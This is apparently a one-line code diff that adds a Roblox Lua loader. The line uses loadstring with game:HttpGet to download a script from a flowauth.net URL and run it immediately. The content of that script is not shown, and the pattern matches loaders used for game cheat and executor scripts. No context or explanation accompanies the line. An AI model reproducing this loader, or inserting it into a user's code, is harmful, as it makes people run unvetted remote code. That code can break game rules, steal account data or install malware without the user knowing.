@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://flowauth.net/v1/loaders/89e7669318abfe953e52e01b51ae7768.lua"))()
